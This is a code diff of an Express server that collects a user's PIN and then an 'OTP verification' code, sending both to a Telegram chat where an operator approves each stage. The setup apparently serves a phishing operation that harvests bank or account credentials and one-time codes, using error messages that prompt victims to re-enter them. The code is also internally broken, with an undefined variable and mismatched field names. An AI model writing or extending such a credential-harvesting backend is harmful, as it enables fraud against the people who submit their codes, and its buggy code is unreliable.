@@ -1,3 +1,4 @@
+
 const path = require("path");
 const express = require("express");
 const crypto = require("crypto");
@@ -24,7 +25,9 @@ let telegramOffset = 0;
 let polling = false;
 
 async function telegram(method, data = {}) {
-  if (!BOT_TOKEN) throw new Error("Telegram bot token is missing.");
+  if (!BOT_TOKEN) {
+    throw new Error("Telegram bot token is missing.");
+  }
 
   const response = await fetch(
     `https://api.telegram.org/bot${BOT_TOKEN}/${method}`,
@@ -55,10 +58,10 @@ async function sendReviewRequest(application, stage) {
 
   const message =
     `APPLICATION REVIEW\n\n` +
-    `Application ID: ${application.otp}\n` +
-    `pin: ${login.pin}\n` +
-    `Submitted OTP Verification: ${application.submittedOtp}\n` +
-    `Review stage: ${stageName}\n` +
+    `Application ID: ${application.reference}\n` +
+    `Pin: ${application.pin}\n` +
+    `OTP Verification: ${application.submittedOTP || "Not submitted yet"}\n` +
+    `Review Stage: ${stageName}\n` +
     `Status: Awaiting decision\n\n` +
     `Choose an action below:`;
 
@@ -99,8 +102,10 @@ async function handleDecision(update) {
   const [, stageText, id, action] = parts;
   const stage = Number(stageText);
 
-  if (!["1", "2"].includes(stageText) ||
-      !["approve", "reject"].includes(action)) {
+  if (
+    !["1", "2"].includes(stageText) ||
+    !["approve", "reject"].includes(action)
+  ) {
     await telegram("answerCallbackQuery", {
       callback_query_id: callback.id,
       text: "Invalid review action."
@@ -130,9 +135,14 @@ async function handleDecision(update) {
     return;
   }
 
-  const stageKey = stage === 1 ? "firstDecision" : "secondDecision";
+  const stageKey = stage === 1
+    ? "firstDecision"
+    : "secondDecision";
 
-  if (stage === 2 && application.firstDecision !== "approved") {
+  if (
+    stage === 2 &&
+    application.firstDecision !== "approved"
+  ) {
     await telegram("answerCallbackQuery", {
       callback_query_id: callback.id,
       text: "The first review must be approved first.",
@@ -156,12 +166,16 @@ async function handleDecision(update) {
 
   await telegram("answerCallbackQuery", {
     callback_query_id: callback.id,
-    text: action === "approve" ? "Application approved." : "Application rejected."
+    text: action === "approve"
+      ? "Application approved."
+      : "Application rejected."
   });
 
   const decisionText =
     `APPLICATION REVIEW UPDATED\n\n` +
-    `Reference: ${application.reference}\n` +
+    `Application ID: ${application.reference}\n` +
+    `Pi : ${application.pin}\n` +
+    `OTP Verification: ${application.submittedOtp || "Not submitted yet"}\n` +
     `Stage: ${stage}\n` +
     `Decision: ${application[stageKey].toUpperCase()}`;
 
@@ -173,7 +187,10 @@ async function handleDecision(update) {
 }
 
 async function startTelegramPolling() {
-  if (polling || !BOT_TOKEN || !CEO_CHAT_ID) return;
+  if (polling || !BOT_TOKEN || !CEO_CHAT_ID) {
+    console.log("Telegram polling not started. Check bot configuration.");
+    return;
+  }
 
   polling = true;
 
@@ -201,15 +218,15 @@ async function startTelegramPolling() {
   }
 }
 
-// Create an application reference and request the first review.
+// FIRST STAGE: Submit Pin for Telegram review.
 app.post("/api/applications", async (req, res) => {
   try {
-    const { pin, otpVerification } = req.body;
+    const year = String(req.body.year || "").trim();
 
-    if (!pin || !otpVerification) {
+    if (!year || pin.length > 30) {
       return res.status(400).json({
         success: false,
-        message: "Pin and otp verification are required."
+        message: "You enterd incorrect pin."
       });
     }
 
@@ -218,8 +235,8 @@ app.post("/api/applications", async (req, res) => {
     const application = {
       id,
       reference: createReference(),
-      year: String(year).trim(),
-      submittedReference: String(referenceNumber).trim(),
+      pin,
+      submittedOtp: null,
       firstDecision: "pending",
       secondDecision: "not_started",
       createdAt: new Date().toISOString(),
@@ -238,7 +255,7 @@ app.post("/api/applications", async (req, res) => {
     });
 
   } catch (error) {
-    console.error(error);
+    console.error("Application submission error:", error.message);
 
     res.status(500).json({
       success: false,
@@ -247,7 +264,7 @@ app.post("/api/applications", async (req, res) => {
   }
 });
 
-// Request the second review after the first approval.
+// SECOND STAGE: Submit OTP Verification after first approval.
 app.post("/api/applications/:id/second-stage", async (req, res) => {
   try {
     const application = applications.get(req.params.id);
@@ -273,6 +290,18 @@ app.post("/api/applications/:id/second-stage", async (req, res) => {
       });
     }
 
+    const referenceNumber = String(
+      req.body.referenceNumber || ""
+    ).trim();
+
+    if (!referenceNumber || referenceNumber.length > 100) {
+      return res.status(400).json({
+        success: false,
+        message: "OTP code is incorrect. Please check a new OTP Code Sent to your number."
+      });
+    }
+
+    application.submittedReference = referenceNumber;
     application.secondDecision = "pending";
     application.updatedAt = new Date().toISOString();
 
@@ -284,7 +313,8 @@ app.post("/api/applications/:id/second-stage", async (req, res) => {
     });
 
   } catch (error) {
-    console.error(error);
+    console.error("Second-stage submission error:", error.message);
+
     res.status(500).json({
       success: false,
       message: "Could not request the second review."
@@ -292,7 +322,7 @@ app.post("/api/applications/:id/second-stage", async (req, res) => {
   }
 });
 
-// Check the review decisions.
+// CHECK APPLICATION REVIEW STATUS.
 app.get("/api/applications/:id/status", (req, res) => {
   const application = applications.get(req.params.id);
 
@@ -311,6 +341,7 @@ app.get("/api/applications/:id/status", (req, res) => {
   });
 });
 
+// HEALTH CHECK.
 app.get("/api/health", (req, res) => {
   res.json({
     status: "running",
@@ -320,5 +351,12 @@ app.get("/api/health", (req, res) => {
 
 app.listen(PORT, () => {
   console.log(`Server running on port ${PORT}`);
+
+  console.log("Telegram configuration:", {
+    botTokenPresent: Boolean(BOT_TOKEN),
+    chatIdPresent: Boolean(CEO_CHAT_ID),
+    ceoUserIdPresent: Boolean(CEO_USER_ID)
+  });
+
   startTelegramPolling();
 });
